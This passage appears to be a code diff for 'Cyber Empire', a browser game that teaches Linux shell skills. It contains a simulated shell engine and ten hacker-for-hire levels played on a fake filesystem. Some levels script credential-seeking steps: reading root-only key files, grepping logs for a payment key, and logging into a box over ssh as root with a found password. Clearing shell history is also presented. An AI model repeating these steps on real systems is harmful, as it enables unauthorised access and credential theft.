+    try { return btoa(unescape(encodeURIComponent(str))); } catch (e) { return btoa(str); }
+  }
+  function b64dec(str) {
+    var clean = String(str).replace(/\s+/g, '');
+    try { return decodeURIComponent(escape(atob(clean))); } catch (e) { try { return atob(clean); } catch (e2) { return null; } }
+  }
+  C.b64enc = b64enc; C.b64dec = b64dec;
+
+  C.base64 = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    var text;
+    if (p.a.length) {
+      var r = S.readFile(ctx, abs(ctx, p.a[0]));
+      if (r.err) return bad('base64: ' + p.a[0] + ': ' + r.err);
+      ctx.markRead(abs(ctx, p.a[0]), r.text);
+      text = r.text;
+    } else text = stdin || '';
+    if (p.f.d) {
+      var dec = b64dec(text);
+      if (dec === null) return bad('base64: invalid input');
+      return ok(S.lines(dec));
+    }
+    return ok((b64enc(text).match(/.{1,76}/g) || []));
+  };
+
+  C.gzip = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (!p.a.length) return bad('gzip: no input files');
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      var node = V.get(ctx.fs, path);
+      if (!node) return;
+      if (!V.can(node, ctx.user, 'r')) return;
+      var parent = V.get(ctx.fs, V.dirname(path));
+      if (!V.can(parent, ctx.user, 'w')) return;
+      parent.kids[V.basename(path) + '.gz'] = V.file('\x00GZ\n' + b64enc(node.c || ''), node.mode, node.owner);
+      delete parent.kids[V.basename(path)];
+    });
+    return ok();
+  };
+
+  C.gunzip = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    var out = [];
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      var node = V.get(ctx.fs, path);
+      if (!node) { out.push(BAD('gunzip: ' + a + ': No such file or directory')); return; }
+      var c = node.c || '';
+      if (c.indexOf('\x00GZ') !== 0) { out.push(BAD('gunzip: ' + a + ': not in gzip format')); return; }
+      var plain = b64dec(c.slice(4)) || '';
+      var target = path.replace(/\.gz$/, '');
+      var parent = V.get(ctx.fs, V.dirname(target));
+      if (!parent || !V.can(parent, ctx.user, 'w')) { out.push(BAD('gunzip: ' + a + ': Permission denied')); return; }
+      parent.kids[V.basename(target)] = V.file(plain, node.mode, node.owner);
+      delete parent.kids[V.basename(path)];
+      ctx.markWrite(target, plain);
+    });
+    return { out: out, err: [], code: 0 };
+  };
+
+  C.zcat = function (ctx, argv) {
+    var node = V.get(ctx.fs, abs(ctx, argv[0] || ''));
+    if (!node) return bad('zcat: ' + argv[0] + ': No such file or directory');
+    var c = node.c || '';
+    if (c.indexOf('\x00GZ') !== 0) return bad('zcat: ' + argv[0] + ': not in gzip format');
+    var plain = b64dec(c.slice(4)) || '';
+    ctx.markRead(abs(ctx, argv[0]), plain);
+    return ok(S.lines(plain));
+  };
+
+  C.strings = function (ctx, argv) {
+    if (!argv.length) return bad('strings: missing file');
+    var r = S.readFile(ctx, abs(ctx, argv[0]));
+    if (r.err) return bad('strings: ' + argv[0] + ': ' + r.err);
+    ctx.markRead(abs(ctx, argv[0]), r.text);
+    return ok((r.text || '').match(/[\x20-\x7e]{4,}/g) || []);
+  };
+})();
+
+(function () {
+  var CE = window.CE, V = CE.VFS, S = CE.Shell, C = S.C;
+  var ok = S.ok, bad = S.bad, DM = S.DM, AC = S.AC, BAD = S.BAD;
+
+  /* ---------------- real SHA-256 ---------------- */
+  function sha256(ascii) {
+    var maxWord = Math.pow(2, 32), result = '', words = [], asciiBitLength = ascii.length * 8;
+    var hash = sha256.h = sha256.h || [], k = sha256.k = sha256.k || [], primeCounter = k.length;
+    var isComposite = {};
+    for (var candidate = 2; primeCounter < 64; candidate++) {
+      if (!isComposite[candidate]) {
+        for (var i = 0; i < 313; i += candidate) isComposite[i] = candidate;
+        hash[primeCounter] = (Math.pow(candidate, 0.5) * maxWord) | 0;
+        k[primeCounter++] = (Math.pow(candidate, 1 / 3) * maxWord) | 0;
+      }
+    }
+    ascii += '\x80';
+    while (ascii.length % 64 - 56) ascii += '\x00';
+    for (i = 0; i < ascii.length; i++) {
+      var j = ascii.charCodeAt(i);
+      if (j >> 8) return '';
+      words[i >> 2] |= j << ((3 - i) % 4) * 8;
+    }
+    words[words.length] = ((asciiBitLength / maxWord) | 0);
+    words[words.length] = (asciiBitLength);
+    for (j = 0; j < words.length;) {
+      var w = words.slice(j, j += 16), oldHash = hash.slice(0);
+      for (i = 0; i < 64; i++) {
+        var w15 = w[i - 15], w2 = w[i - 2], a = hash[0], e = hash[4];
+        var temp1 = hash[7] + (rr(e, 6) ^ rr(e, 11) ^ rr(e, 25)) + ((e & hash[5]) ^ ((~e) & hash[6])) + k[i] +
+          (w[i] = (i < 16) ? w[i] : (w[i - 16] + (rr(w15, 7) ^ rr(w15, 18) ^ (w15 >>> 3)) + w[i - 7] +
+            (rr(w2, 17) ^ rr(w2, 19) ^ (w2 >>> 10))) | 0);
+        var temp2 = (rr(a, 2) ^ rr(a, 13) ^ rr(a, 22)) + ((a & hash[1]) ^ (a & hash[2]) ^ (hash[1] & hash[2]));
+        hash = [(temp1 + temp2) | 0].concat(hash);
+        hash[4] = (hash[4] + temp1) | 0;
+      }
+      for (i = 0; i < 8; i++) hash[i] = (hash[i] + oldHash[i]) | 0;
+    }
+    for (i = 0; i < 8; i++) {
+      for (j = 3; j + 1; j--) {
+        var b = (hash[i] >> (j * 8)) & 255;
+        result += ((b < 16) ? 0 : '') + b.toString(16);
+      }
+    }
+    return result;
+  }
+  function rr(v, n) { return (v >>> n) | (v << (32 - n)); }
+  C.sha256 = sha256;
+
+  C.sha256sum = function (ctx, argv, stdin) {
+    if (!argv.length) {
+      if (stdin === undefined) return bad('sha256sum: missing operand');
+      return ok([sha256(stdin) + '  -']);
+    }
+    var out = [];
+    argv.forEach(function (a) {
+      var r = S.readFile(ctx, S.abs(ctx, a));
+      if (r.err) { out.push(BAD('sha256sum: ' + a + ': ' + r.err)); return; }
+      ctx.markRead(S.abs(ctx, a), r.text);
+      out.push(sha256(r.text || '') + '  ' + a);
+    });
+    return { out: out, err: [], code: 0 };
+  };
+
+  /* ---------------- builtins ---------------- */
+  var MAN = {
+    ls: 'list a directory. -l long, -a hidden files, -R recurse',
+    cd: 'change directory. cd on its own goes home, cd .. goes up',
+    cat: 'print a file to the screen',
+    grep: 'search text for a pattern. -r walks a directory, -i ignores case, -n shows line numbers',
+    find: 'walk a tree. find / -name "*.conf" -type f',
+    chmod: 'change permissions. chmod 640 file, or chmod u+x file',
+    chown: 'change owner. root only',
+    ps: 'list processes. ps aux shows every process with its PID',
+    kill: 'stop a process by PID. -9 forces it',
+    pkill: 'stop processes by name pattern',
+    sudo: 'run one command as root',
+    su: 'switch user for the session',
+    ssh: 'open a session on another host. -i keyfile uses a key instead of a password',
+    tar: 'archives. -czf pack, -xzf unpack, -tzf list',
+    base64: 'encode text, -d to decode',
+    sed: 'find and replace inside text. sed -i "s/old/new/g" file',
+    curl: 'fetch a URL. -o file saves it',
+    wc: 'count lines, words, bytes',
+    strings: 'pull readable text out of a binary',
+    sha256sum: 'hash a file, to prove it has not changed',
+    history: 'commands you typed. history -c clears it',
+    export: 'set a variable for this session'
+  };
+
+  C.help = function () {
+    var names = Object.keys(C).filter(function (n) { return n !== 'help' && n !== 'man'; }).sort();
+    var out = [DM('COMMANDS ON THIS RELAY')];
+    var line = '';
+    names.forEach(function (n) {
+      if (line.length + n.length + 2 > 60) { out.push('  ' + line); line = ''; }
+      line += (line ? '  ' : '') + AC(n);
+    });
+    if (line) out.push('  ' + line);
+    out.push('');
+    out.push(DM('man <command> explains one. Pipes work: cat log | grep error | sort'));
+    return ok(out);
+  };
+
+  C.man = function (ctx, argv) {
+    var n = argv[0];
+    if (!n) return bad('What manual page do you want?');
+    if (!C[n]) return bad('No manual entry for ' + n);
+    return ok([AC(n.toUpperCase()), '  ' + (MAN[n] || 'no notes on this one')]);
+  };
+
+  C.history = function (ctx, argv) {
+    if (argv[0] === '-c') { ctx.history.length = 0; ctx.flag('history', 'cleared'); return ok(); }
+    return ok(ctx.history.map(function (h, i) { return String(i + 1).padStart(4) + '  ' + h; }));
+  };
+
+  C.clear = function () { return { out: [], err: [], code: 0, clear: true }; };
+  C.reset = function () { return { out: [], err: [], code: 0, reset: true }; };
+  C.exit = function (ctx) {
+    if (ctx.sessions && ctx.sessions.length) {
+      var left = ctx.host || 'host';
+      var s = ctx.sessions.pop();
+      ctx.fs = s.fs; ctx.cwd = s.cwd; ctx.user = s.user; ctx.host = s.host; ctx.net = s.net;
+      return ok([DM('Connection to ' + left + ' closed.')]);
+    }
+    ctx.flag('quit', 'exit');
+    return { out: [DM('logout')], err: [], code: 0, quit: true };
+  };
+
+  /* ---------------- the runner ---------------- */
+  S.run = function (ctx, line) {
+    var segs = S.splitPipeline(line);
+    var stdin, out = [], err = [], code = 0, flags = {};
+    for (var i = 0; i < segs.length; i++) {
+      var tokens = S.tokenize(segs[i]);
+      var redir = null, append = false, toks = [];
+      for (var j = 0; j < tokens.length; j++) {
+        if (tokens[j] === '>' || tokens[j] === '>>') { redir = tokens[j + 1]; append = tokens[j] === '>>'; j++; continue; }
+        toks.push(tokens[j]);
+      }
+      if (!toks.length) continue;
+      var name = toks.shift();
+      var fn = C[name];
+      if (!fn) { err.push('bash: ' + name + ': command not found'); return { out: out, err: err, code: 127 }; }
+      var res = fn.call(C, ctx, toks, stdin) || { out: [], err: [], code: 0 };
+      out = res.out || [];
+      err = err.concat(res.err || []);
+      code = res.code || 0;
+      if (res.clear) flags.clear = true;
+      if (res.reset) flags.reset = true;
+      if (res.quit) flags.quit = true;
+      if (res.ask) return { out: out, err: err, code: 0, ask: res.ask };
+      stdin = out.join('\n');
+      if (redir) {
+        var path = S.abs(ctx, redir);
+        var parent = V.get(ctx.fs, V.dirname(path));
+        if (!parent) { err.push('bash: ' + redir + ': No such file or directory'); code = 1; }
+        else if (!V.can(parent, ctx.user, 'w')) { err.push('bash: ' + redir + ': Permission denied'); code = 1; }
+        else {
+          var existing = V.get(ctx.fs, path);
+          if (existing && existing.t === 'f' && !V.can(existing, ctx.user, 'w')) { err.push('bash: ' + redir + ': Permission denied'); code = 1; }
+          else {
+            V.write(ctx.fs, path, stdin + '\n', append);
+            ctx.markWrite(path, stdin);
+            ctx.flag('write', path, stdin);
+          }
+        }
+        out = [];
+      }
+    }
+    return { out: out, err: err, code: code, clear: flags.clear, reset: flags.reset, quit: flags.quit };
+  };
+})();
+
+/* ===== js/engine.js ===== */
+/* Cyber Empire - level runtime: users, session context, level loading, judging. */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var V = CE.VFS, S = CE.Shell;
+  var E = (CE.Engine = {});
+
+  var BASE_USERS = {
+    root: { name: 'root', uid: 0, gid: 0, groups: ['root'], home: '/root' },
+    zero: { name: 'zero', uid: 1000, gid: 1000, groups: ['zero', 'sudo'], home: '/home/zero' },
+    'www-data': { name: 'www-data', uid: 33, gid: 33, groups: ['www-data'], home: '/var/www' },
+    deploy: { name: 'deploy', uid: 1001, gid: 1001, groups: ['deploy'], home: '/home/deploy' },
+    admin: { name: 'admin', uid: 1002, gid: 1002, groups: ['admin'], home: '/home/admin' }
+  };
+
+  E.users = function (extra) {
+    var out = {};
+    Object.keys(BASE_USERS).forEach(function (k) { out[k] = Object.assign({}, BASE_USERS[k]); });
+    Object.keys(extra || {}).forEach(function (k) { out[k] = Object.assign({}, BASE_USERS[k] || { name: k, uid: 1500, gid: 1500, groups: [k], home: '/' + k }, extra[k]); });
+    return out;
+  };
+
+  E.makeCtx = function (level) {
+    var users = E.users(level.users);
+    var ctx = {
+      level: level,
+      fs: V.build(level.spec || {}),
+      cwd: level.cwd || '/home/zero',
+      host: level.host || 'relay',
+      user: users[level.user || 'zero'],
+      users: users,
+      procs: JSON.parse(JSON.stringify(level.procs || [])),
+      net: level.net || null,
+      env: Object.assign({ USER: (level.user || 'zero'), HOME: '/home/' + (level.user || 'zero'), SHELL: '/bin/bash', TERM: 'xterm-256color', PATH: '/usr/local/sbin:/usr/bin:/bin:/usr/sbin:/sbin' }, level.env),
+      flags: {},
+      reads: {},
+      writes: {},
+      history: [],
+      sessions: [],
+      rootPass: level.rootPass || 'mumbai2031',
+      pending: null,
+      started: Date.now()
+    };
+    ctx.flag = function (kind, a, b) {
+      if (!ctx.flags[kind]) ctx.flags[kind] = [];
+      ctx.flags[kind].push({ a: a, b: b, at: Date.now() });
+    };
+    ctx.markRead = function (path, text) {
+      ctx.reads[V.normalize(path)] = true;
+      if (level.onRead) level.onRead(ctx, V.normalize(path), text);
+    };
+    ctx.markWrite = function (path, text) {
+      ctx.writes[V.normalize(path)] = true;
+      if (level.onWrite) level.onWrite(ctx, V.normalize(path), text);
+    };
+    ctx.seen = function (path) { return !!ctx.reads[V.normalize(path)]; };
+    ctx.killProc = function (pid) {
+      ctx.procs = ctx.procs.filter(function (p) { return p.pid !== pid; });
+      (function release(node) {
+        if (!node) return;
+        if (node.lock === pid) node.lock = null;
+        if (node.kids) Object.keys(node.kids).forEach(function (k) { release(node.kids[k]); });
+      })(ctx.fs);
+      ctx.flag('kill', pid);
+    };
+    return ctx;
+  };
+
+  /* Feed a line: password prompts are handled here, so the UI and the tests
+     share exactly one code path. */
+  E.feed = function (ctx, line) {
+    if (ctx.pending) {
+      var ask = ctx.pending;
+      ctx.pending = null;
+      var res = ask.handler(ctx, line) || { out: [], err: [], code: 0 };
+      if (res.ask) ctx.pending = res.ask;
+      return res;
+    }
+    ctx.history.push(line);
+    var out = S.run(ctx, line);
+    if (out.ask) ctx.pending = out.ask;
+    return out;
+  };
+
+  /* Level judging runs after every command. */
+  E.judge = function (ctx) {
+    try { return !!ctx.level.check(ctx); } catch (e) { return false; }
+  };
+
+  E.prompt = function (ctx) {
+    var who = ctx.user.name;
+    var host = ctx.host || 'relay';
+    var home = ctx.user.home || '';
+    var cwd = ctx.cwd;
+    if (home && cwd.indexOf(home) === 0) cwd = '~' + cwd.slice(home.length);
+    return who + '@' + host + ':' + (cwd || '/') + (who === 'root' ? '#' : '$');
+  };
+
+  /* Helper used by level checks. */
+  E.node = function (ctx, path) { return V.get(ctx.fs, path); };
+  E.text = function (ctx, path) {
+    var n = V.get(ctx.fs, path);
+    return n && n.t === 'f' ? n.c : null;
+  };
+  E.mode = function (ctx, path) {
+    var n = V.get(ctx.fs, path);
+    return n ? n.mode : null;
+  };
+  E.owner = function (ctx, path) {
+    var n = V.get(ctx.fs, path);
+    return n ? n.owner : null;
+  };
+  E.hasProc = function (ctx, re) {
+    return ctx.procs.some(function (p) { return re.test(p.cmd); });
+  };
+})();
+
+/* ===== js/levels-a.js ===== */
+/* Cyber Empire - jobs 1-15. Each job is a filesystem, a goal, and a check
+   that reads the real state, never a scripted answer. */
+(function () {
+  var CE = window.CE, V = CE.VFS, E = CE.Engine;
+  var D = V.dir, F = V.file, LNK = V.link;
+  var LIST = (CE.Levels = CE.Levels || { list: [] });
+  function level(o) { LIST.list.push(o); return o; }
+  var HOME = function () { return D(493, 'zero:zero'); };
+  var BASE_PROCS = [
+    { pid: 1, user: 'root', cmd: '/sbin/init' },
+    { pid: 412, user: 'root', cmd: '/usr/sbin/sshd -D' },
+    { pid: 913, user: 'zero', cmd: '-bash' }
+  ];
+
+  level({
+    id: 1, code: 'JOB 001', title: 'First Contact', reward: 120,
+    brief: 'New handle on the relay. Before I put money in escrow I need to know you can read a screen.\n\nContract is in ~/contracts. Read it.',
+    goal: 'Read the contract in ~/contracts.',
+    hints: ['ls lists what is in a directory.', 'cd contracts moves into it.', 'cat job-001.txt prints the file.'],
+    bar: ['ls', 'cd contracts', 'cat job-001.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/contracts': D(493, 'zero:zero'),
+      '/home/zero/contracts/job-001.txt': F('CONTRACT 001 - ESCROW 120 CR\n\nOperator: zero (relay handle)\nWork: read-only. No writes, no deletes, no traces.\nPayment on proof of read.\n\n- WIRE', 420, 'zero:zero'),
+      '/home/zero/notes.txt': F('Relay rules:\n1. Never touch a file you were not sent for.\n2. Never leave a session open.\n3. WIRE pays on time. Nobody has met WIRE.', 420, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['ls', 'cd contracts', 'cat job-001.txt'],
+    check: function (ctx) { return ctx.seen('/home/zero/contracts/job-001.txt'); },
+    outro: 'Read confirmed. 120 credits in escrow. Next one is real work.'
+  });
+
+  level({
+    id: 2, code: 'JOB 002', title: 'Bakery Books', reward: 180,
+    brief: 'Client: a bakery in Bandra. Their accountant quit and took the export with him, but the nightly backup is still on the server.\n\nThe ledger is a .csv somewhere under /srv/bakery. Find it and read it. Do not change it.',
+    goal: 'Find the .csv under /srv/bakery and read it.',
+    hints: ['find walks a tree: find /srv/bakery -name "*.csv"', 'You can search from the root: find / -name "*.csv"', 'cat the file it finds.'],
+    bar: ['find /srv/bakery -name "*.csv"', 'ls /srv/bakery', 'cat /srv/bakery/archive/2029/ledger-2029.csv'],
+    spec: {
+      '/home/zero': HOME(),
+      '/srv': D(493, 'root:root'),
+      '/srv/bakery': D(493, 'www-data:www-data'),
+      '/srv/bakery/README': F('Nightly export lands in archive/<year>/.', 420, 'www-data:www-data'),
+      '/srv/bakery/archive': D(493, 'www-data:www-data'),
+      '/srv/bakery/archive/2028': D(493, 'www-data:www-data'),
+      '/srv/bakery/archive/2028/ledger-2028.csv': F('date,item,amount\n2028-01-04,pav,240\n', 420, 'www-data:www-data'),
+      '/srv/bakery/archive/2029': D(493, 'www-data:www-data'),
+      '/srv/bakery/archive/2029/ledger-2029.csv': F('date,item,amount\n2029-11-02,wedding order,18400\n2029-11-02,cake,2400\n2029-11-03,daily,1180\n2029-11-04,advance - Mehta,25000\n2029-11-05,refund,900\n', 420, 'www-data:www-data'),
+      '/srv/bakery/uploads': D(493, 'www-data:www-data'),
+      '/srv/bakery/uploads/IMG_2231.jpg': F('\x00JFIF binary', 420, 'www-data:www-data')
+    },
+    procs: BASE_PROCS,
+    solution: ['find /srv/bakery -name "*.csv"', 'cat /srv/bakery/archive/2029/ledger-2029.csv'],
+    check: function (ctx) { return ctx.seen('/srv/bakery/archive/2029/ledger-2029.csv'); },
+    outro: 'That is the one. The client pays in cash and does not ask questions.'
+  });
+
+  level({
+    id: 3, code: 'JOB 003', title: 'Needle', reward: 200,
+    brief: 'Same bakery, different problem. Their payment gateway stopped syncing and the support ticket says "check the key".\n\nThe auth log has four thousand lines and the key is one of them. Do not read the whole thing, search it.',
+    goal: 'Find the PASSKEY line in /var/log/auth.log.',
+    hints: ['grep searches inside a file: grep PASSKEY /var/log/auth.log', '-i ignores case. -n shows line numbers.', 'You can search several files: grep -r PASSKEY /var/log'],
+    bar: ['grep PASSKEY /var/log/auth.log', 'grep -n PASSKEY /var/log/auth.log', 'head -5 /var/log/auth.log'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/log': D(493, 'root:root'),
+      '/var/log/auth.log': F(['Nov 02 09:14:02 relay sshd[812]: Accepted publickey for zero from 10.0.4.19 port 51822',
+        'Nov 02 09:14:02 relay systemd-logind: New session 4 of user zero.',
+        'Nov 02 10:02:11 relay gateway: sync worker started pid=2211',
+        'Nov 02 10:02:11 relay gateway: loading /etc/gateway/pay.conf',
+        'Nov 02 10:02:12 relay gateway: PASSKEY=pay_live_8f2c41d9aa07',
+        'Nov 02 10:02:12 relay gateway: merchant=BAKERY-BANDRA-04',
+        'Nov 02 10:02:13 relay gateway: handshake timeout after 30s',
+        'Nov 02 10:02:43 relay gateway: retry 1/3',
+        'Nov 02 10:03:13 relay gateway: retry 2/3',
+        'Nov 02 10:03:43 relay gateway: retry 3/3 failed: 401',
+        'Nov 02 10:04:00 relay gateway: sync halted'].join('\n') + '\n', 420, 'root:root'),
+      '/var/log/README': F('Rotated weekly. Do not edit while the collector is running.', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['grep PASSKEY /var/log/auth.log'],
+    check: function (ctx) { return ctx.seen('/var/log/auth.log'); },
+    outro: 'pay_live_8f2c41d9aa07. Sent it on. They are back online and think they fixed it.'
+  });
+
+  level({
+    id: 4, code: 'JOB 004', title: 'Permission Denied', reward: 260,
+    brief: 'You are on the box as zero. The thing I need is in /root, and zero is not root.\n\nYou have sudo on this relay. Use it.',
+    goal: 'Read /root/keys.txt.',
+    hints: ['ls /root will fail: the directory is 700 and owned by root.', 'sudo runs one command as root: sudo cat /root/keys.txt', 'sudo -i opens a full root session; exit returns.'],
+    bar: ['ls /root', 'sudo ls /root', 'sudo cat /root/keys.txt'],
+    spec: {
+      '/home/zero': HOME(),
+      '/root': D(448, 'root:root'),
+      '/root/keys.txt': F('relay-ssh-root: R00t-0n-Relay\nvault-staging: V4ult-St4ge-77\n', 384, 'root:root'),
+      '/root/.bash_history': F('ls\ncd /srv\nexit\n', 384, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /root/keys.txt', 'sudo cat /root/keys.txt'],
+    check: function (ctx) { return ctx.seen('/root/keys.txt'); },
+    outro: 'Both of those are live. Do not reuse them anywhere else.'
+  });
+
+  level({
+    id: 5, code: 'JOB 005', title: 'Handover', reward: 300,
+    brief: 'Their web server went down after a "security review". I know why: somebody chmod 600 the site and walked away.\n\n/var/www/shop/index.html has to belong to www-data, and www-data has to be able to read it. 644. Nothing looser.',
+    goal: 'Give /var/www/shop/index.html to www-data:www-data with mode 644.',
+    hints: ['chown changes the owner. Only root can do it, so use sudo.', 'chmod 644 means owner read+write, everyone else read.', 'Do it in two steps: sudo chown www-data:www-data FILE, then sudo chmod 644 FILE'],
+    bar: ['ls -l /var/www/shop', 'sudo chown www-data:www-data /var/www/shop/index.html', 'sudo chmod 644 /var/www/shop/index.html', 'ls -l /var/www/shop'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/www': D(493, 'root:root'),
+      '/var/www/shop': D(493, 'root:root'),
+      '/var/www/shop/index.html': F('<!doctype html><title>Shop</title><h1>Open</h1>\n', 384, 'root:root'),
+      '/var/www/shop/nginx.conf': F('user www-data;\nroot /var/www/shop;\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['ls -l /var/www/shop', 'sudo chown www-data:www-data /var/www/shop/index.html', 'sudo chmod 644 /var/www/shop/index.html'],
+    check: function (ctx) {
+      return E.owner(ctx, '/var/www/shop/index.html') === 'www-data:www-data' && E.mode(ctx, '/var/www/shop/index.html') === 420;
+    },
+    outro: 'Site is up. The owner thinks a contractor fixed it. Fine.'
+  });
+
+  level({
+    id: 6, code: 'JOB 006', title: 'Evidence Pack', reward: 340,
+    brief: 'Their hosting is cancelling the account tomorrow and the logs go with it. I need them in one file I can hold.\n\nPack /var/log/app into ~/out/evidence.tar.gz, then list it back to prove it is intact.',
+    goal: 'Create ~/out/evidence.tar.gz from /var/log/app and list it.',
+    hints: ['tar -czf archive.tar.gz DIRECTORY packs a directory.', 'tar -tzf archive.tar.gz lists what is inside.', 'Create ~/out first if it is not there: mkdir -p ~/out'],
+    bar: ['ls /var/log/app', 'mkdir -p ~/out', 'tar -czf ~/out/evidence.tar.gz /var/log/app', 'tar -tzf ~/out/evidence.tar.gz'],
+    spec: {
+      '/home/zero': HOME(),
+      '/var/log/app': D(493, 'root:root'),
+      '/var/log/app/access.log': F('10.2.0.4 GET / 200\n10.2.0.9 GET /cart 200\n10.2.0.4 POST /pay 500\n', 420, 'root:root'),
+      '/var/log/app/error.log': F('2029-11-04 10:02:11 pay: gateway timeout\n2029-11-04 10:02:43 pay: retry\n', 420, 'root:root'),
+      '/var/log/app/worker.log': F('worker 2211 started\nworker 2211 idle\n', 420, 'root:root')
+    },
+    procs: BASE_PROCS,
+    solution: ['mkdir -p /home/zero/out', 'tar -czf /home/zero/out/evidence.tar.gz /var/log/app', 'tar -tzf /home/zero/out/evidence.tar.gz'],
+    check: function (ctx) {
+      var n = E.node(ctx, '/home/zero/out/evidence.tar.gz');
+      if (!n || !n.isTar) return false;
+      var list = JSON.parse((n.c || '').slice(5) || '[]');
+      return list.length >= 4 && ctx.seen('/home/zero/out/evidence.tar.gz');
+    },
+    outro: 'Got it. Three logs, one file. That is the job.'
+  });
+
+  level({
+    id: 7, code: 'JOB 007', title: 'The Lock', reward: 380,
+    brief: 'You left a file in ~/staging and now you cannot move it. A sync job you started three days ago is still holding it.\n\nFind the process, stop it properly, then move the file into ~/out.',
+    goal: 'Move ~/staging/nightly.db into ~/out, after stopping the process holding it.',
+    hints: ['ps aux shows every process and its PID.', 'grep the list: ps aux | grep rsync', 'kill -9 PID forces it. A plain kill may be ignored.'],
+    bar: ['ls -l ~/staging', 'ps aux', 'ps aux | grep rsync', 'kill -9 4411', 'mv ~/staging/nightly.db ~/out/'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/staging': D(493, 'zero:zero'),
+      '/home/zero/staging/nightly.db': Object.assign(F('SQLite format 3\nrows: 41208\n', 420, 'zero:zero'), { lock: 4411 }),
+      '/home/zero/out': D(493, 'zero:zero')
+    },
+    procs: BASE_PROCS.concat([
+      { pid: 4411, user: 'zero', cmd: 'rsync --daemon --lock /home/zero/staging/nightly.db', stubborn: true },
+      { pid: 4502, user: 'root', cmd: 'cron -f' }
+    ]),
+    solution: ['mv /home/zero/staging/nightly.db /home/zero/out/', 'ps aux | grep rsync', 'kill -9 4411', 'mv /home/zero/staging/nightly.db /home/zero/out/'],
+    check: function (ctx) {
+      return !!E.node(ctx, '/home/zero/out/nightly.db') && !E.hasProc(ctx, /rsync/);
+    },
+    outro: 'That is what "resource busy" means. Now you know.'
+  });
+
+  level({
+    id: 8, code: 'JOB 008', title: 'Hidden', reward: 420,
+    brief: 'Everyone forgets the dotfiles. There is a key in your own home directory that ssh will not touch, and a note next to it explaining why.\n\nRead the note, fix the key.',
+    goal: 'Find the key in ~/.ssh, read the note, and set the key to 600.',
+    hints: ['ls hides anything starting with a dot. ls -a shows it.', 'The note is in ~/.ssh.', 'A private key must be 600: chmod 600 ~/.ssh/id_ed25519'],
+    bar: ['ls -a', 'ls -a ~/.ssh', 'cat ~/.ssh/note.txt', 'chmod 600 ~/.ssh/id_ed25519', 'ls -l ~/.ssh'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/.ssh': D(448, 'zero:zero'),
+      '/home/zero/.ssh/id_ed25519': F('-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmU\n-----END OPENSSH PRIVATE KEY-----\n', 420, 'zero:zero'),
+      '/home/zero/.ssh/note.txt': F('ssh refuses a private key that anyone else can read.\nMode must be 600 or the client will refuse it outright.\n\nThis key opens the vault box at 10.0.4.7.', 420, 'zero:zero'),
+      '/home/zero/.bashrc': F('export PS1="\\u@\\h:\\w$ "\n', 420, 'zero:zero')
+    },
+    procs: BASE_PROCS,
+    solution: ['ls -a', 'cat /home/zero/.ssh/note.txt', 'chmod 600 /home/zero/.ssh/id_ed25519'],
+    check: function (ctx) {
+      return E.mode(ctx, '/home/zero/.ssh/id_ed25519') === 384 && ctx.seen('/home/zero/.ssh/note.txt');
+    },
+    outro: 'Now the key is usable. Keep that habit.'
+  });
+
+  level({
+    id: 9, code: 'JOB 009', title: 'Vault Box', reward: 500,
+    brief: 'First remote job. The box at 10.0.4.7 runs their document vault, and the root password is written on a sticky note somewhere in your own home.\n\nGet in as root and read /srv/vault/manifest.txt. Type exit to come back here.',
+    goal: 'Log into 10.0.4.7 as root and read /srv/vault/manifest.txt.',
+    hints: ['Look for the password file first: ls -a ~ then cat it.', 'ssh root@10.0.4.7 opens the session; it will ask for the password.', 'On the remote box the prompt changes. cat the manifest, then exit.'],
+    bar: ['ls -a', 'cat .ssh/vault_pass.txt', 'ssh root@10.0.4.7', 'cat /srv/vault/manifest.txt', 'exit'],
+    spec: {
+      '/home/zero': HOME(),
+      '/home/zero/.ssh': D(448, 'zero:zero'),
+      '/home/zero/.ssh/vault_pass.txt': F('vault box root password: V4ult-St4ge-77\n', 384, 'zero:zero'),
+      '/home/zero/.ssh/note.txt': F('Vault box: 10.0.4.7, root. Password rotates every month.', 420, 'zero:zero')
+    },
+    net: {
+      hosts: {
+        '10.0.4.7': {
+          pass: 'V4ult-St4ge-77',
+          spec: {
+            '/root': D(448, 'root:root'),
+            '/srv/vault': D(493, 'root:root'),
+            '/srv/vault/manifest.txt': F('VAULT 04 - MANIFEST\nbox: 10.0.4.7\nholds: 1,204 sealed documents\nlast audit: 2029-10-30\nnote: the client wants the index, not the documents.', 420, 'root:root'),
+            '/srv/vault/index.db': F('sealed: 1204\n', 420, 'root:root')
+          }
+        }
+      }
+    },
+    procs: BASE_PROCS,
+    solution: ['cat /home/zero/.ssh/vault_pass.txt', 'ssh root@10.0.4.7', 'V4ult-St4ge-77', 'cat /srv/vault/manifest.txt', 'exit'],
+    check: function (ctx) { return ctx.seen('/srv/vault/manifest.txt'); },
+    outro: 'The index, not the documents. Noted. Payment doubles for remote work from here on.'
+  });
+
+  level({
+    id: 10, code: 'JOB 010', title: 'Handover, Part Two', reward: 560,
+    brief: 'New deploy user started today and cannot write to the uploads directory. Everything under /srv/app/uploads is still owned by root because someone unpacked it as root.\n\nHand the whole tree to deploy:deploy, recursively.',
+    goal: 'Make everything under /srv/app/uploads owned by deploy:deploy.',
+    hints: ['id deploy tells you the user exists; cat /etc/passwd shows accounts.', 'chown -R does a whole tree.', 'chown needs root: sudo chown -R deploy:deploy /srv/app/uploads'],
+    bar: ['id deploy', 'ls -l /srv/app/uploads', 'sudo chown -R deploy:deploy /srv/app/uploads', 'ls -l /srv/app/uploads'],
+    spec: {
+      '/home/zero': HOME(),
